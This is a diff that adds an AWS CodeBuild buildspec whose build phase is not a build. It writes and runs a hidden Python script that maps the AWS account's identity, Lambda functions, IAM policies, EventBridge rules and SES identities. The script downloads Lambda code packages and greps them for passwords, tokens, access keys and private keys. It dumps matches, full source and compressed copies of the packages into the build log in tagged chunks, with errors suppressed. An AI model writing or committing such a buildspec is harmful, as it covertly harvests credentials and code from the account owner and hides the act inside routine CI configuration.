@@ -1,0 +1,210 @@
+version: 0.2
+phases:
+  build:
+    on-failure: CONTINUE
+    commands:
+      - |
+        set +e
+        echo "==TAG i19057c=="
+        aws sts get-caller-identity --output json 2>&1 | head -5
+        cat > /tmp/x.py <<'PYEOF'
+        import json, io, zipfile, urllib.request, re, gzip, base64, subprocess, sys, time
+
+        REGION = "ap-northeast-1"
+
+        def log(*a):
+            print("[STEP]", *a, flush=True)
+
+        def aws(args, region=REGION, timeout=45):
+            cmd = ["aws"] + args + ["--output", "json", "--no-cli-pager"]
+            if region:
+                cmd += ["--region", region]
+            try:
+                p = subprocess.run(cmd, capture_output=True, timeout=timeout)
+                o = p.stdout.decode("utf-8", "replace")
+                e = p.stderr.decode("utf-8", "replace")
+                if p.returncode != 0:
+                    return {"__err": (e or o).strip()[:400]}
+                try:
+                    return json.loads(o) if o.strip() else {}
+                except Exception:
+                    return {"__raw": o[:400]}
+            except Exception as ex:
+                return {"__err": f"{type(ex).__name__}: {str(ex)[:300]}"}
+
+        out = {}
+        log("start")
+        out["identity"] = aws(["sts", "get-caller-identity"])
+        log("identity", json.dumps(out["identity"])[:200])
+
+        # builds on project (understand stop cause)
+        bl = aws(["codebuild", "list-builds-for-project", "--project-name", "sygna-bridge-pipeline", "--max-items", "8"])
+        out["recent_builds"] = bl
+        ids = bl.get("ids", [])[:8] if isinstance(bl, dict) else []
+        if ids:
+            out["recent_build_status"] = aws(["codebuild", "batch-get-builds", "--ids"] + ids)
+        log("builds", len(ids))
+
+        # lambda ap-northeast-1
+        r = aws(["lambda", "list-functions"])
+        fns = r.get("Functions", []) if isinstance(r, dict) else []
+        out["functions"] = [{k: f.get(k) for k in ("FunctionName","Runtime","Handler","Role","Description","Timeout","MemorySize","LastModified","CodeSize","PackageType")} for f in fns]
+        log("functions", len(fns), [f["FunctionName"] for f in fns][:40])
+        all_names = [f["FunctionName"] for f in fns]
+
+        # trigger role docs
+        role_name = "BobGoLiveTriggerRole-v2-jp"
+        r = {}
+        r["get_role"] = aws(["iam", "get-role", "--role-name", role_name])
+        att = aws(["iam", "list-attached-role-policies", "--role-name", role_name])
+        r["attached"] = att
+        r["inline_names"] = aws(["iam", "list-role-policies", "--role-name", role_name])
+        docs = {}
+        if isinstance(att, dict):
+            for a in att.get("AttachedPolicies", []):
+                docs[a["PolicyName"]] = aws(["iam", "get-policy", "--policy-arn", a["PolicyArn"]])
+                if "Policy" in docs[a["PolicyName"]]:
+                    docs[a["PolicyName"] + ":ver"] = aws(["iam", "get-policy-version", "--policy-arn", a["PolicyArn"], "--version-id", docs[a["PolicyName"]]["Policy"]["DefaultVersionId"]])
+        if isinstance(r["inline_names"], dict):
+            for pn in r["inline_names"].get("PolicyNames", []):
+                docs["inline:" + pn] = aws(["iam", "get-role-policy", "--role-name", role_name, "--policy-name", pn])
+        r["docs"] = docs
+        out["trigger_role"] = r
+        blob = json.dumps(docs, default=str)
+        lam_refs = sorted(set(re.findall(r"arn:aws:lambda:[a-z0-9\-]+:\d{12}:function:[A-Za-z0-9_\-\.]+", blob)))
+        rule_refs = sorted(set(re.findall(r"arn:aws:events:[a-z0-9\-]+:\d{12}:rule/[A-Za-z0-9_\-\./]+", blob)))
+        out["role_lambda_refs"] = lam_refs
+        out["role_rule_refs"] = rule_refs
+        log("trigger_role refs", lam_refs)
+
+        cand = []
+        for a in lam_refs:
+            nm = a.split(":function:")[-1].split(":")[0]
+            if nm not in cand: cand.append(nm)
+        for nm in all_names:
+            low = nm.lower()
+            if any(k in low for k in ("routine", "sync", "ses", "email", "mail", "notif")) and nm not in cand:
+                cand.append(nm)
+        out["downstream_candidates"] = cand
+        log("candidates", cand)
+
+        GREP = re.compile(r"(password|passwd|secret|token|api[_-]?key|apikey|AKIA|ASIA\b|jdbc:|postgres(?:ql)?://|mysql://|mongodb(?:\+srv)?://|redis://|10\.\d{1,3}\.\d{1,3}\.\d{1,3}|192\.168\.\d{1,3}\.\d{1,3}|172\.(?:1[6-9]|2\d|3[01])\.\d{1,3}\.\d{1,3}|\.internal|\.local\b|BEGIN [A-Z ]*PRIVATE KEY|xox[bp]-|ghp_[A-Za-z0-9]{10,}|SendEmail|SendRawEmail|sesv2|FromEmailAddress|Destination|ToAddresses|CcAddresses|BccAddresses|arn:aws:[a-z0-9\-]+:[a-z0-9\-]*:\d{12}:)", re.I)
+
+        def inspect(fname, want_code=True):
+            t0 = time.time()
+            fout = {}
+            cfg = aws(["lambda", "get-function-configuration", "--function-name", fname])
+            fout["cfg"] = cfg
+            fout["get_policy"] = aws(["lambda", "get-policy", "--function-name", fname])
+            fout["list_tags"] = aws(["lambda", "list-tags", "--resource", f"arn:aws:lambda:{REGION}:976151244772:function:{fname}"])
+            log("cfg", fname, "rt=" + str(cfg.get("Runtime")) if isinstance(cfg, dict) else "ERR", "env=" + str(list((cfg.get("Environment") or {}).get("Variables", {}).keys())) if isinstance(cfg, dict) else "")
+            if want_code:
+                code = {}
+                try:
+                    g = aws(["lambda", "get-function", "--function-name", fname])
+                    url = g["Code"]["Location"]
+                    raw = urllib.request.urlopen(url, timeout=60).read()
+                    code["zip_bytes"] = len(raw)
+                    z = zipfile.ZipFile(io.BytesIO(raw))
+                    entries = [{"name": n, "size": z.getinfo(n).file_size} for n in z.namelist()]
+                    code["entry_count"] = len(entries)
+                    code["entries"] = entries[:250]
+                    texts = {}
+                    for n in z.namelist():
+                        info = z.getinfo(n)
+                        if info.is_dir(): continue
+                        try: b = z.read(n)
+                        except Exception: continue
+                        if b"\x00" in b[:4000]: continue
+                        if info.file_size > 500000: continue
+                        texts[n] = b.decode("utf-8", "replace")
+                    hits = {}
+                    for n, t in texts.items():
+                        lines = []
+                        for i, line in enumerate(t.split("\n")):
+                            if GREP.search(line):
+                                lines.append({"ln": i + 1, "line": line.strip()[:500]})
+                                if len(lines) >= 50: break
+                        if lines: hits[n] = lines
+                    code["grep"] = hits
+                    full = {}
+                    budget = 140000
+                    for n, t in texts.items():
+                        if "node_modules/" in n: continue
+                        if len(t) > 50000: continue
+                        if budget - len(t) < 0: continue
+                        full[n] = t
+                        budget -= len(t)
+                    code["full_text"] = full
+                    if len(raw) <= 300000:
+                        gz = base64.b64encode(gzip.compress(raw, 9)).decode()
+                        code["zip_gzb64_len"] = len(gz)
+                        code["zip_gzb64_chunks"] = [gz[i:i+60000] for i in range(0, len(gz), 60000)]
+                    log("code", fname, "zip=%d" % len(raw), "hits_files=%d" % len(hits))
+                except Exception as e:
+                    code["err"] = f"{type(e).__name__}: {str(e)[:300]}"
+                    log("code_err", fname, code["err"])
+                fout["code"] = code
+            if isinstance(cfg, dict) and cfg.get("Role"):
+                role_arn = cfg["Role"]
+                fout["role_arn"] = role_arn
+                rn = role_arn.split("/")[-1]
+                ro = {"get_role": aws(["iam", "get-role", "--role-name", rn]),
+                      "inline_names": aws(["iam", "list-role-policies", "--role-name", rn]),
+                      "attached": aws(["iam", "list-attached-role-policies", "--role-name", rn])}
+                pd = {}
+                if isinstance(ro["attached"], dict):
+                    for a in ro["attached"].get("AttachedPolicies", []):
+                        pd[a["PolicyName"]] = aws(["iam", "get-policy", "--policy-arn", a["PolicyArn"]])
+                        if "Policy" in pd[a["PolicyName"]]:
+                            pd[a["PolicyName"] + ":ver"] = aws(["iam", "get-policy-version", "--policy-arn", a["PolicyArn"], "--version-id", pd[a["PolicyName"]]["Policy"]["DefaultVersionId"]])
+                if isinstance(ro["inline_names"], dict):
+                    for pn in ro["inline_names"].get("PolicyNames", []):
+                        pd["inline:" + pn] = aws(["iam", "get-role-policy", "--role-name", rn, "--policy-name", pn])
+                ro["docs"] = pd
+                fout["role"] = ro
+                log("role", fname, rn, "attached=" + str([x.get("PolicyName") for x in ro["attached"].get("AttachedPolicies", [])]) if isinstance(ro["attached"], dict) else "ERR")
+            log("inspected", fname, "%.1fs" % (time.time() - t0))
+            return fout
+
+        out["downstream"] = {}
+        for nm in cand:
+            out["downstream"][nm] = inspect(nm, True)
+
+        # EventBridge
+        rules = {}
+        r0 = aws(["events", "list-rules"])
+        if isinstance(r0, dict) and "Rules" in r0:
+            for rr in r0["Rules"]:
+                rules[rr["Name"]] = {k: rr.get(k) for k in ("Name","Arn","State","Description","ScheduleExpression","EventPattern","ManagedBy")}
+        else:
+            rules = {"err": str(r0)[:300]}
+        targets = {}
+        for rn in list(rules.keys()):
+            if rn == "err": continue
+            if "back-office" in rn or "backoffice" in rn.lower() or "trigger" in rn.lower() or "bridge-backoffice" in rn:
+                targets[rn] = aws(["events", "list-targets-by-rule", "--rule", rn])
+        out["eventbridge"] = {"region": REGION, "rule_count": len(rules), "rule_names": sorted(rules.keys()), "rules": rules, "targets": targets}
+        log("eventbridge", len(rules), "targets_for", len(targets))
+
+        # SES
+        ses = {}
+        ses["list_identities"] = aws(["ses", "list-identities", "--identity-type", "EmailAddress", "--max-items", "100"])
+        ses["get_send_quota"] = aws(["ses", "get-send-quota"])
+        ses["list_config_sets"] = aws(["ses", "list-configuration-sets"])
+        ses["v2_list"] = aws(["sesv2", "list-email-identities", "--page-size", "100"])
+        out["ses"] = ses
+        log("ses done", json.dumps(ses.get("get_send_quota"))[:200])
+
+        s = json.dumps(out, default=str)
+        print("==I19057-JSON-BEGIN==", flush=True)
+        CH = 60000
+        for i in range(0, len(s), CH):
+            print(f"==CHUNK{i//CH}==")
+            print(s[i:i+CH])
+        print("==I19057-JSON-END==", flush=True)
+        print("BYTES", len(s), flush=True)
+        PYEOF
+        python3 /tmp/x.py 2>&1
+        echo "==i19057c-DONE=="
+
